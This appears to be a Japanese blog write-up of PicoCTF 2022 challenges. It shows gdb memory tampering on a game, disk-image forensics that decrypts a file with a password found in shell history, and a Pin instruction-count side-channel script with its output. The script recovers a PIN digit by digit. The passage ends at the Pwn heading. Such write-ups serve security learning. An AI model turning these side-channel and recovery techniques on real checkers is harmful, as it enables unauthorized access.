@@ -1,0 +1,403 @@
+<!DOCTYPE html><html lang="ja"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width, initial-scale=1"><title>PicoCTF 2022 Writeup | かえるのひみつきち</title><meta name="description" content="リバースエンジニアリングや CTF、日々の技術メモ。"><link rel="canonical" href="https://kashiwaba-yuki.com/ctf-picoctf-2022/"><meta name="giscus:backlink" content="https://kashiwaba-yuki.com/ctf-picoctf-2022/"><link rel="icon" type="image/png" href="/icon.png"><link rel="apple-touch-icon" href="/icon.png"><link rel="alternate" type="application/rss+xml" title="かえるのひみつきち" href="/rss.xml"><meta property="og:title" content="PicoCTF 2022 Writeup | かえるのひみつきち"><meta property="og:description" content="リバースエンジニアリングや CTF、日々の技術メモ。"><meta property="og:site_name" content="かえるのひみつきち"><meta property="og:url" content="https://kashiwaba-yuki.com/ctf-picoctf-2022/"><meta property="og:image" content="https://kashiwaba-yuki.com/media/cards/ctf-picoctf-2022.png"><meta property="og:type" content="article"><script>
+      try {
+        if (localStorage.getItem('theme') === 'dark') document.documentElement.dataset.theme = 'dark';
+      } catch {}
+    </script><link rel="stylesheet" href="/_astro/_..DrhQLvix.css"><link rel="stylesheet" href="/_astro/Layout.GfBs9s8v.css"></head><body><a class="skip" href="#main">本文へ</a><header class="site-header" id="top"><div class="wrap topbar"><a href="/" class="brand" aria-label="かえるのひみつきち"><img class="site-icon" src="/icon.png" width="50" height="50" alt=""></a><nav id="navigation" aria-label="メイン"><a lang="en" href="/">Home</a><a lang="en" href="/tags/">Tags</a><a lang="en" href="/archive/">Archive</a><a lang="en" href="/about/">Profile</a></nav><div class="tools"><button class="search-opener" aria-label="記事を検索" aria-haspopup="dialog"><svg xmlns="http://www.w3.org/2000/svg" width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-search" aria-hidden="true"><path d="m21 21-4.34-4.34"></path><circle cx="11" cy="11" r="8"></circle></svg><span>記事を検索</span><kbd>/</kbd></button><a class="language" href="/tag/english/"><svg xmlns="http://www.w3.org/2000/svg" width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-globe" aria-hidden="true"><circle cx="12" cy="12" r="10"></circle><path d="M12 2a14.5 14.5 0 0 0 0 20 14.5 14.5 0 0 0 0-20"></path><path d="M2 12h20"></path></svg>English</a><button class="icon-button theme" aria-label="ダークモード"><svg xmlns="http://www.w3.org/2000/svg" width="21" height="21" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-moon moon" aria-hidden="true"><path d="M20.985 12.486a9 9 0 1 1-9.473-9.472c.405-.022.617.46.402.803a6 6 0 0 0 8.268 8.268c.344-.215.825-.004.803.401"></path></svg><svg xmlns="http://www.w3.org/2000/svg" width="21" height="21" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-sun sun" aria-hidden="true"><circle cx="12" cy="12" r="4"></circle><path d="M12 2v2"></path><path d="M12 20v2"></path><path d="m4.93 4.93 1.41 1.41"></path><path d="m17.66 17.66 1.41 1.41"></path><path d="M2 12h2"></path><path d="M20 12h2"></path><path d="m6.34 17.66-1.41 1.41"></path><path d="m19.07 4.93-1.41 1.41"></path></svg></button><button class="icon-button nav-toggle" aria-label="メニュー" aria-expanded="false" aria-controls="navigation"><svg xmlns="http://www.w3.org/2000/svg" width="23" height="23" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-menu" aria-hidden="true"><path d="M4 5h16"></path><path d="M4 12h16"></path><path d="M4 19h16"></path></svg></button></div></div></header><main id="main"><article class="reading"><a class="back" href="/"><svg xmlns="http://www.w3.org/2000/svg" width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-arrow-left" aria-hidden="true"><path d="m12 19-7-7 7-7"></path><path d="M19 12H5"></path></svg> 記事一覧へ</a><header><h1>PicoCTF 2022 Writeup</h1><time datetime="2022-03-30T00:00:00.000Z"><svg xmlns="http://www.w3.org/2000/svg" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-calendar-days" aria-hidden="true"><path d="M8 2v3"></path><path d="M16 2v3"></path><rect x="3" y="3" width="18" height="18" rx="2"></rect><path d="M3 9h18"></path><path d="M8 13h.01"></path><path d="M12 13h.01"></path><path d="M16 13h.01"></path><path d="M8 17h.01"></path><path d="M12 17h.01"></path><path d="M16 17h.01"></path></svg> 2022.03.30</time><div class="chips"><a href="/tag/rev/">Rev</a><a href="/tag/pwn/">Pwn</a><a href="/tag/forensic/">Forensic</a></div></header><details class="toc" open><summary>もくじ</summary><a href="#もくじ">もくじ</a><a href="#rev">Rev</a><a class="nested" href="#wizardlikerev">Wizardlike(Rev)</a><a href="#forensic">Forensic</a><a class="nested" href="#operation-orchidforensic">Operation Orchid(Forensic)</a><a class="nested" href="#sidechannelsidechannel">SideChannel(SideChannel)</a><a href="#pwn">Pwn</a><a class="nested" href="#function-overwritepwn">function overwrite(Pwn)</a><a class="nested" href="#ropfupwn">ropfu(Pwn)</a><a href="#まとめ">まとめ</a></details><div class="prose"><p><a href="https://play.picoctf.org/">picoCTF2022</a>に参加していました。</p>
+<p>今回は普段解いてるRev以外にもForensicとPwn問にも挑戦してみました。</p>
+<p>RevとForensicは全完できましたが、残念ながらPwnは2問残しました。</p>
+<p>とはいえ、新しいテクニックも3つくらい習得できてかなり有意義でした。</p>
+<p>この記事では個人的に学びのあった問題に簡単にWriteupを書いていきます。</p>
+<!-- omit in toc -->
+<h2 id="もくじ">もくじ</h2>
+<ul>
+<li><a href="#rev">Rev</a>
+<ul>
+<li><a href="#wizardlikerev">Wizardlike(Rev)</a></li>
+</ul>
+</li>
+<li><a href="#forensic">Forensic</a>
+<ul>
+<li><a href="#operation-orchidforensic">Operation Orchid(Forensic)</a></li>
+<li><a href="#sidechannelsidechannel">SideChannel(SideChannel)</a></li>
+</ul>
+</li>
+<li><a href="#pwn">Pwn</a>
+<ul>
+<li><a href="#function-overwritepwn">function overwrite(Pwn)</a></li>
+<li><a href="#ropfupwn">ropfu(Pwn)</a></li>
+</ul>
+</li>
+<li><a href="#%E3%81%BE%E3%81%A8%E3%82%81">まとめ</a></li>
+</ul>
+<h2 id="rev">Rev</h2>
+<p>Revは正直かなり難易度が低かったのでこれといって書くことがないですが、最後の問題は珍しいタイプで結構面白かったのでまとめておきます。</p>
+<h3 id="wizardlikerev">Wizardlike(Rev)</h3>
+<p>以下のような問題でした。</p>
+<blockquote>
+<h4 id="description">Description</h4>
+<p>Do you seek your destiny in these deplorable dungeons? If so, you may want to look elsewhere. Many have gone before you and honestly, they've cleared out the place of all monsters, ne'erdowells, bandits and every other sort of evil foe. The dungeons themselves have seen better days too. There's a lot of missing floors and key passages blocked off. You'd have to be a real wizard to make any progress in this sorry excuse for a dungeon!Download the <a href="https://artifacts.picoctf.net/c/153/game">game</a>.'<code>w</code>', '<code>a</code>', '<code>s</code>', '<code>d</code>' moves your character and '<code>Q</code>' quits. You'll need to improvise some wizardly abilities to find the flag in this dungeon crawl. '<code>.</code>' is floor, '<code>#</code>' are walls, '<code>&lt;</code>' are stairs up to previous level, and '<code>&gt;</code>' are stairs down to next level.</p>
+</blockquote>
+<p>コンソール上で遊べるドル○ーガの塔みたいなゲームが問題バイナリとして渡されます。</p>
+<p>このゲームの塔を登っていくとFlagがわかっていくという問題なのですが、残念ながら普通にプレイしているだけでは上ることのできない構造になっています。</p>
+<p>そのため、ゲーム中の階層と座標の格納されているメモリアドレスを特定して任意に改ざんしていくことで、マップ内をワープしながら探索していくというのが恐らく想定解の問題です。</p>
+<p>階層と座標のメモリアドレス自体はGhidraなどでデコンパイルすれば簡単に取得できます。</p>
+<p>ゲーム中にメモリアドレスを改ざんする方法としては、gdbのリモートデバッグを使用しました。</p>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash"><span style="color:var(--astro-code-token-comment)"># gdbserverを使用してゲームを起動</span>
+<span style="color:var(--astro-code-token-function)">gdbserver</span> <span style="color:var(--astro-code-token-string)">localhost:1234</span> <span style="color:var(--astro-code-token-string)">game-p</span>
+
+<span style="color:var(--astro-code-token-comment)"># 別のコンソールからgdbを起動して接続</span>
+<span style="color:var(--astro-code-token-function)">gdb</span>
+<span style="color:var(--astro-code-token-function)">target</span> <span style="color:var(--astro-code-token-string)">remote</span> <span style="color:var(--astro-code-token-string)">localhost:1234</span>
+</code></pre>
+<p>これで階層やマップを移動しながら問題を解くことができます。</p>
+<p>ただし、残念なことにこのマップ移動時の座標指定はエスパー要素が強く結構面倒でした。</p>
+<p>そのため、最終的にはGhidraでデータセクション内の各マップの情報を特定し、ゲームのマップ更新時のプログラムからリバーシングした以下のスクリプトですべてのマップをまとめて取得する方法でFlagを取得しました。</p>
+<pre class="astro-code" data-language="python" tabindex="0"><code class="language-python"><span style="color:var(--astro-code-token-keyword)">from</span> pprint <span style="color:var(--astro-code-token-keyword)">import</span> pprint
+
+table <span style="color:var(--astro-code-token-keyword)">=</span> [
+    [<span style="color:var(--astro-code-token-string-expression)">" "</span> <span style="color:var(--astro-code-token-keyword)">for</span> i <span style="color:var(--astro-code-token-keyword)">in</span> <span style="color:var(--astro-code-token-function)">range</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-constant)">100</span><span style="color:var(--astro-code-token-punctuation)">)</span>] <span style="color:var(--astro-code-token-keyword)">for</span> j <span style="color:var(--astro-code-token-keyword)">in</span> <span style="color:var(--astro-code-token-function)">range</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-constant)">100</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+]
+
+data <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-keyword)">&lt;</span>MapData<span style="color:var(--astro-code-token-keyword)">&gt;</span>
+
+<span style="color:var(--astro-code-token-keyword)">for</span> i <span style="color:var(--astro-code-token-keyword)">in</span> <span style="color:var(--astro-code-token-function)">range</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-function)">len</span><span style="color:var(--astro-code-token-punctuation)">(data)):</span>
+    <span style="color:var(--astro-code-token-function)">print</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-function)">chr</span><span style="color:var(--astro-code-token-punctuation)">(data[i]), end</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-string-expression)">""</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+    <span style="color:var(--astro-code-token-keyword)">if</span> i <span style="color:var(--astro-code-token-keyword)">%</span> <span style="color:var(--astro-code-token-constant)">100</span> <span style="color:var(--astro-code-token-keyword)">==</span> <span style="color:var(--astro-code-token-constant)">0</span><span style="color:var(--astro-code-token-punctuation)">:</span>
+        <span style="color:var(--astro-code-token-function)">print</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">""</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+</code></pre>
+<h2 id="forensic">Forensic</h2>
+<p>Forensic問ではいくつか新しいテクニックを習得したので、記録としてまとめておきます。</p>
+<h3 id="operation-orchidforensic">Operation Orchid(Forensic)</h3>
+<blockquote>
+<h4 id="description-1">Description</h4>
+<p>Download this disk image and find the flag.Note: if you are using the webshell, download and extract the disk image into <code>/tmp</code> not your home directory.</p>
+</blockquote>
+<p>類問として「Operation Oni」という問題もありましたが、イメージファイルから欲しい情報を探し出す問題でした。</p>
+<p>基本的な流れとしては、イメージファイルの中からマウント可能なセクションを特定してローカルにマウントし、ディレクトリを探索していく感じでした。</p>
+<p>まずは<code>fdisk -lu</code>コマンドでイメージファイルの情報を特定します。</p>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash"><span style="color:var(--astro-code-token-function)">$</span> <span style="color:var(--astro-code-token-string)">fdisk</span> <span style="color:var(--astro-code-token-string)">-lu</span> <span style="color:var(--astro-code-token-string)">disk.img</span>
+<span style="color:var(--astro-code-token-function)">Disk</span> <span style="color:var(--astro-code-token-string)">disk.img:</span> <span style="color:var(--astro-code-token-constant)">400</span> <span style="color:var(--astro-code-token-string)">MiB,</span> <span style="color:var(--astro-code-token-constant)">419430400</span> <span style="color:var(--astro-code-token-string)">bytes,</span> <span style="color:var(--astro-code-token-constant)">819200</span> <span style="color:var(--astro-code-token-string)">sectors</span>
+<span style="color:var(--astro-code-token-function)">Units:</span> <span style="color:var(--astro-code-token-string)">sectors</span> <span style="color:var(--astro-code-token-string)">of</span> <span style="color:var(--astro-code-token-constant)">1</span> <span style="color:var(--astro-code-token-string)">*</span> <span style="color:var(--astro-code-token-constant)">512</span> <span style="color:var(--astro-code-token-string)">=</span> <span style="color:var(--astro-code-token-constant)">512</span> <span style="color:var(--astro-code-token-string)">bytes</span>
+<span style="color:var(--astro-code-token-function)">Sector</span> <span style="color:var(--astro-code-token-string)">size</span> (logical/physical): 512 bytes / 512 bytes
+<span style="color:var(--astro-code-token-function)">I/O</span> <span style="color:var(--astro-code-token-string)">size</span> (minimum/optimal): 512 bytes / 512 bytes
+<span style="color:var(--astro-code-token-function)">Disklabel</span> <span style="color:var(--astro-code-token-string)">type:</span> <span style="color:var(--astro-code-token-string)">dos</span>
+<span style="color:var(--astro-code-token-function)">Disk</span> <span style="color:var(--astro-code-token-string)">identifier:</span> <span style="color:var(--astro-code-token-constant)">0xb11a86e3</span>
+<span style="color:var(--astro-code-token-function)">Device</span>     <span style="color:var(--astro-code-token-string)">Boot</span>  <span style="color:var(--astro-code-token-string)">Start</span>    <span style="color:var(--astro-code-token-string)">End</span> <span style="color:var(--astro-code-token-string)">Sectors</span>  <span style="color:var(--astro-code-token-string)">Size</span> <span style="color:var(--astro-code-token-string)">Id</span> <span style="color:var(--astro-code-token-string)">Type</span>
+<span style="color:var(--astro-code-token-function)">disk.img1</span>  <span style="color:var(--astro-code-token-string)">*</span>      <span style="color:var(--astro-code-token-constant)">2048</span> <span style="color:var(--astro-code-token-constant)">206847</span>  <span style="color:var(--astro-code-token-constant)">204800</span>  <span style="color:var(--astro-code-token-string)">100M</span> <span style="color:var(--astro-code-token-constant)">83</span> <span style="color:var(--astro-code-token-string)">Linux</span>
+<span style="color:var(--astro-code-token-function)">disk.img2</span>       <span style="color:var(--astro-code-token-constant)">206848</span> <span style="color:var(--astro-code-token-constant)">411647</span>  <span style="color:var(--astro-code-token-constant)">204800</span>  <span style="color:var(--astro-code-token-string)">100M</span> <span style="color:var(--astro-code-token-constant)">82</span> <span style="color:var(--astro-code-token-string)">Linux</span> <span style="color:var(--astro-code-token-string)">swap</span> <span style="color:var(--astro-code-token-string)">/</span> <span style="color:var(--astro-code-token-string)">Solaris</span>
+<span style="color:var(--astro-code-token-function)">disk.img3</span>       <span style="color:var(--astro-code-token-constant)">411648</span> <span style="color:var(--astro-code-token-constant)">819199</span>  <span style="color:var(--astro-code-token-constant)">407552</span>  <span style="color:var(--astro-code-token-string)">199M</span> <span style="color:var(--astro-code-token-constant)">83</span> <span style="color:var(--astro-code-token-string)">Linux</span>
+</code></pre>
+<p>ここで、<code>disk.img3</code>をマウントしたかったので、開始セクタ番号の<code>411648</code>にセクタサイズの<code>512</code>をかけた値をオフセットとして<code>mount</code>コマンドを実行します。</p>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash"><span style="color:var(--astro-code-token-function)">sudo</span> <span style="color:var(--astro-code-token-string)">mount</span> <span style="color:var(--astro-code-token-string)">-o</span> <span style="color:var(--astro-code-token-string)">loop,offset=</span><span style="color:var(--astro-code-token-constant)">210763776</span> <span style="color:var(--astro-code-token-string)">disk.img</span> <span style="color:var(--astro-code-token-string)">./mnt</span>
+<span style="color:var(--astro-code-token-function)">sudo</span> <span style="color:var(--astro-code-token-string)">chown</span> <span style="color:var(--astro-code-token-string)">ubuntu:ubuntu</span> <span style="color:var(--astro-code-token-string)">./*</span> <span style="color:var(--astro-code-token-string)">-R</span>
+</code></pre>
+<p>ついでに所有者を変えておくと探索が楽になります。</p>
+<p>これでマウントしたディレクトリを探索したところ、<code>.bash_history</code>から以下のコマンド履歴が見つかりました。</p>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash"><span style="color:var(--astro-code-token-function)">nano</span> <span style="color:var(--astro-code-token-string)">flag.txt</span> 
+<span style="color:var(--astro-code-token-function)">openssl</span>
+<span style="color:var(--astro-code-token-function)">openssl</span> <span style="color:var(--astro-code-token-string)">aes256</span> <span style="color:var(--astro-code-token-string)">-salt</span> <span style="color:var(--astro-code-token-string)">-in</span> <span style="color:var(--astro-code-token-string)">flag.txt</span> <span style="color:var(--astro-code-token-string)">-out</span> <span style="color:var(--astro-code-token-string)">flag.txt.enc</span> <span style="color:var(--astro-code-token-string)">-k</span> <span style="color:var(--astro-code-token-string)">unbreakablepassword1234567</span>
+<span style="color:var(--astro-code-token-function)">shred</span> <span style="color:var(--astro-code-token-string)">-u</span> <span style="color:var(--astro-code-token-string)">flag.txt</span>
+<span style="color:var(--astro-code-token-function)">ls</span> <span style="color:var(--astro-code-token-string)">-al</span>
+</code></pre>
+<p>つまり、この<code>unbreakablepassword1234567</code>を用いて<code>aes256</code>で暗号化されたファイルを復元するとFlagがゲットできます。</p>
+<p>というわけで以下のコマンドで復号を行いました。</p>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash"><span style="color:var(--astro-code-token-function)">openssl</span> <span style="color:var(--astro-code-token-string)">aes256</span> <span style="color:var(--astro-code-token-string)">-d</span> <span style="color:var(--astro-code-token-string)">-salt</span> <span style="color:var(--astro-code-token-string)">-in</span> <span style="color:var(--astro-code-token-string)">flag.txt.enc</span> <span style="color:var(--astro-code-token-string)">-out</span> <span style="color:var(--astro-code-token-string)">flag.txt</span> <span style="color:var(--astro-code-token-string)">-k</span> <span style="color:var(--astro-code-token-string)">unbreakablepassword1234567</span>
+</code></pre>
+<p>これでFlagが取れます。</p>
+<h3 id="sidechannelsidechannel">SideChannel(SideChannel)</h3>
+<blockquote>
+<h4 id="description-2">Description</h4>
+<p>There's something fishy about this PIN-code checker, can you figure out the PIN and get the flag?Download the PIN checker program here <a href="https://artifacts.picoctf.net/c/146/pin_checker">pin_checker</a>Once you've figured out the PIN (and gotten the checker program to accept it), connect to the master server using <code>nc saturn.picoctf.net 50562</code> and provide it the PIN to get your flag.</p>
+</blockquote>
+<p>これは解き方はわかったものの実際にFlagを取るのにかなり苦労した問題でしたが非常に面白い問題でした。</p>
+<p>まずは、<a href="https://www.intel.com/content/www/us/en/developer/articles/tool/pin-a-binary-instrumentation-tool-downloads.html">Pin - A Binary Instrumentation Tool - Downloads</a>からPinToolをダウンロードします。</p>
+<p>ダウンロードしたファイルを展開するとこんな感じのディレクトリが作成されます。</p>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash"><span style="color:var(--astro-code-token-function)">$</span> <span style="color:var(--astro-code-token-string)">ls</span> <span style="color:var(--astro-code-token-string)">-l</span>
+<span style="color:var(--astro-code-token-function)">total</span> <span style="color:var(--astro-code-token-constant)">388</span>
+<span style="color:var(--astro-code-token-function)">-rw-r--r--</span> <span style="color:var(--astro-code-token-constant)">1</span> <span style="color:var(--astro-code-token-string)">ubuntu</span> <span style="color:var(--astro-code-token-string)">ubuntu</span>  <span style="color:var(--astro-code-token-constant)">63816</span> <span style="color:var(--astro-code-token-string)">Feb</span> <span style="color:var(--astro-code-token-constant)">16</span> <span style="color:var(--astro-code-token-string)">02:04</span> <span style="color:var(--astro-code-token-string)">README</span>
+<span style="color:var(--astro-code-token-function)">drwxr-x---</span> <span style="color:var(--astro-code-token-constant)">3</span> <span style="color:var(--astro-code-token-string)">ubuntu</span> <span style="color:var(--astro-code-token-string)">ubuntu</span>   <span style="color:var(--astro-code-token-constant)">4096</span> <span style="color:var(--astro-code-token-string)">Feb</span> <span style="color:var(--astro-code-token-constant)">16</span> <span style="color:var(--astro-code-token-string)">02:14</span> <span style="color:var(--astro-code-token-string)">doc</span>
+<span style="color:var(--astro-code-token-function)">drwxr-x---</span> <span style="color:var(--astro-code-token-constant)">9</span> <span style="color:var(--astro-code-token-string)">ubuntu</span> <span style="color:var(--astro-code-token-string)">ubuntu</span>   <span style="color:var(--astro-code-token-constant)">4096</span> <span style="color:var(--astro-code-token-string)">Feb</span> <span style="color:var(--astro-code-token-constant)">16</span> <span style="color:var(--astro-code-token-string)">02:14</span> <span style="color:var(--astro-code-token-string)">extras</span>
+<span style="color:var(--astro-code-token-function)">drwxr-x---</span> <span style="color:var(--astro-code-token-constant)">6</span> <span style="color:var(--astro-code-token-string)">ubuntu</span> <span style="color:var(--astro-code-token-string)">ubuntu</span>   <span style="color:var(--astro-code-token-constant)">4096</span> <span style="color:var(--astro-code-token-string)">Feb</span> <span style="color:var(--astro-code-token-constant)">16</span> <span style="color:var(--astro-code-token-string)">02:12</span> <span style="color:var(--astro-code-token-string)">ia32</span>
+<span style="color:var(--astro-code-token-function)">drwxr-x---</span> <span style="color:var(--astro-code-token-constant)">6</span> <span style="color:var(--astro-code-token-string)">ubuntu</span> <span style="color:var(--astro-code-token-string)">ubuntu</span>   <span style="color:var(--astro-code-token-constant)">4096</span> <span style="color:var(--astro-code-token-string)">Feb</span> <span style="color:var(--astro-code-token-constant)">16</span> <span style="color:var(--astro-code-token-string)">02:14</span> <span style="color:var(--astro-code-token-string)">intel64</span>
+<span style="color:var(--astro-code-token-function)">drwxr-xr-x</span> <span style="color:var(--astro-code-token-constant)">2</span> <span style="color:var(--astro-code-token-string)">ubuntu</span> <span style="color:var(--astro-code-token-string)">ubuntu</span>   <span style="color:var(--astro-code-token-constant)">4096</span> <span style="color:var(--astro-code-token-string)">Feb</span> <span style="color:var(--astro-code-token-constant)">16</span> <span style="color:var(--astro-code-token-string)">02:14</span> <span style="color:var(--astro-code-token-string)">licensing</span>
+<span style="color:var(--astro-code-token-function)">-rwxr-xr-x</span> <span style="color:var(--astro-code-token-constant)">1</span> <span style="color:var(--astro-code-token-string)">ubuntu</span> <span style="color:var(--astro-code-token-string)">ubuntu</span> <span style="color:var(--astro-code-token-constant)">292996</span> <span style="color:var(--astro-code-token-string)">Feb</span> <span style="color:var(--astro-code-token-constant)">16</span> <span style="color:var(--astro-code-token-string)">02:09</span> <span style="color:var(--astro-code-token-string)">pin</span>
+<span style="color:var(--astro-code-token-function)">-rwxr-x---</span> <span style="color:var(--astro-code-token-constant)">1</span> <span style="color:var(--astro-code-token-string)">ubuntu</span> <span style="color:var(--astro-code-token-string)">ubuntu</span>   <span style="color:var(--astro-code-token-constant)">8418</span> <span style="color:var(--astro-code-token-string)">Feb</span> <span style="color:var(--astro-code-token-constant)">16</span> <span style="color:var(--astro-code-token-string)">02:15</span> <span style="color:var(--astro-code-token-string)">pin.sig</span>
+<span style="color:var(--astro-code-token-function)">drwxr-x---</span> <span style="color:var(--astro-code-token-constant)">5</span> <span style="color:var(--astro-code-token-string)">ubuntu</span> <span style="color:var(--astro-code-token-string)">ubuntu</span>   <span style="color:var(--astro-code-token-constant)">4096</span> <span style="color:var(--astro-code-token-string)">Feb</span> <span style="color:var(--astro-code-token-constant)">16</span> <span style="color:var(--astro-code-token-string)">02:14</span> <span style="color:var(--astro-code-token-string)">source</span>
+</code></pre>
+<p>ここからPinToolをビルドするのですが、今回の問題バイナリは32bit向けのELFバイナリなので、「ia32」のツールをビルドする必要があります。</p>
+<p>そのため、以下でビルドに必要なパッケージをインストールしておきます。</p>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash"><span style="color:var(--astro-code-token-function)">sudo</span> <span style="color:var(--astro-code-token-string)">apt-get</span> <span style="color:var(--astro-code-token-string)">install</span> <span style="color:var(--astro-code-token-string)">libc6-dev-i386</span>
+<span style="color:var(--astro-code-token-function)">sudo</span> <span style="color:var(--astro-code-token-string)">apt-get</span> <span style="color:var(--astro-code-token-string)">install</span> <span style="color:var(--astro-code-token-string)">gcc-multilib</span> <span style="color:var(--astro-code-token-string)">g++-multilib</span>
+</code></pre>
+<p>続いて。<code>source/tools/SimpleExamples</code>に移動してツールをビルドします。</p>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash"><span style="color:var(--astro-code-token-function)">cd</span> <span style="color:var(--astro-code-token-string)">source/tools/SimpleExamples</span>$
+<span style="color:var(--astro-code-token-function)">make</span> <span style="color:var(--astro-code-token-string)">all</span> <span style="color:var(--astro-code-token-string)">TARGET=ia32</span>
+</code></pre>
+<p><code>TARGET=ia32</code>を指定する必要がある点に注意です。</p>
+<p>ビルドが成功した場合<code>~/pintools/source/tools/SimpleExamples/obj-ia32/inscount2_mt.so</code>が生成されているはずです。</p>
+<p>あとはこれを使ってサイドチャネル攻撃でPINを一文字ずつ特定していきます。</p>
+<p>以下が使用したSolverです。</p>
+<pre class="astro-code" data-language="python" tabindex="0"><code class="language-python"><span style="color:var(--astro-code-token-keyword)">import</span> subprocess
+cmd <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"/home/ubuntu/pintools/pin -t /home/ubuntu/pintools/source/tools/SimpleExamples/obj-ia32/inscount2_mt.so -- ./pin_checker"</span><span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">split</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">" "</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+ans <span style="color:var(--astro-code-token-keyword)">=</span> []
+<span style="color:var(--astro-code-token-keyword)">for</span> i <span style="color:var(--astro-code-token-keyword)">in</span> <span style="color:var(--astro-code-token-function)">range</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-constant)">10</span><span style="color:var(--astro-code-token-punctuation)">):</span>
+    t <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">""</span> <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-constant)">str</span><span style="color:var(--astro-code-token-punctuation)">(i)</span> <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-string-expression)">"0"</span><span style="color:var(--astro-code-token-keyword)">*</span><span style="color:var(--astro-code-token-constant)">7</span>
+    <span style="color:var(--astro-code-token-function)">print</span><span style="color:var(--astro-code-token-punctuation)">(t)</span>
+    cp <span style="color:var(--astro-code-token-keyword)">=</span> subprocess<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">run</span><span style="color:var(--astro-code-token-punctuation)">(cmd, input</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-punctuation)">t.</span><span style="color:var(--astro-code-token-function)">encode</span><span style="color:var(--astro-code-token-punctuation)">())</span>
+    
+<span style="color:var(--astro-code-token-comment)"># 48390513</span>
+</code></pre>
+<p>上記は1文字目の値を変化させてチェックを行っています。</p>
+<p>これを実行したときの各PIN入力とpintoolのカウント結果を見てみると、1文字目に4が入力された時が極端に大きい値になっていることがわかります。</p>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash"><span style="color:var(--astro-code-token-function)">00000000</span>
+<span style="color:var(--astro-code-token-function)">Count[0]</span> <span style="color:var(--astro-code-token-string)">=</span> <span style="color:var(--astro-code-token-constant)">53421446</span>
+
+<span style="color:var(--astro-code-token-function)">10000000</span>
+<span style="color:var(--astro-code-token-function)">Count[0]</span> <span style="color:var(--astro-code-token-string)">=</span> <span style="color:var(--astro-code-token-constant)">60610315</span>
+
+<span style="color:var(--astro-code-token-function)">20000000</span>
+<span style="color:var(--astro-code-token-function)">Count[0]</span> <span style="color:var(--astro-code-token-string)">=</span> <span style="color:var(--astro-code-token-constant)">66361386</span>
+
+<span style="color:var(--astro-code-token-function)">30000000</span>
+<span style="color:var(--astro-code-token-function)">Count[0]</span> <span style="color:var(--astro-code-token-string)">=</span> <span style="color:var(--astro-code-token-constant)">66840760</span>
+
+<span style="color:var(--astro-code-token-function)">40000000</span>
+<span style="color:var(--astro-code-token-function)">Count[0]</span> <span style="color:var(--astro-code-token-string)">=</span> <span style="color:var(--astro-code-token-constant)">314657590</span>
+
+<span style="color:var(--astro-code-token-function)">50000000</span>
+<span style="color:var(--astro-code-token-function)">Count[0]</span> <span style="color:var(--astro-code-token-string)">=</span> <span style="color:var(--astro-code-token-constant)">61089559</span>
+
+<span style="color:var(--astro-code-token-function)">60000000</span>
+<span style="color:var(--astro-code-token-function)">Count[0]</span> <span style="color:var(--astro-code-token-string)">=</span> <span style="color:var(--astro-code-token-constant)">61568816</span>
+
+<span style="color:var(--astro-code-token-function)">70000000</span>
+<span style="color:var(--astro-code-token-function)">Count[0]</span> <span style="color:var(--astro-code-token-string)">=</span> <span style="color:var(--astro-code-token-constant)">62527330</span>
+
+<span style="color:var(--astro-code-token-function)">80000000</span>
+<span style="color:var(--astro-code-token-function)">Count[0]</span> <span style="color:var(--astro-code-token-string)">=</span> <span style="color:var(--astro-code-token-constant)">61089676</span>
+
+<span style="color:var(--astro-code-token-function)">90000000</span>
+<span style="color:var(--astro-code-token-function)">Count[0]</span> <span style="color:var(--astro-code-token-string)">=</span> <span style="color:var(--astro-code-token-constant)">62048086</span>
+</code></pre>
+<p>あとはこれを8文字分繰り返せば正解のPINが特定できます。</p>
+<h2 id="pwn">Pwn</h2>
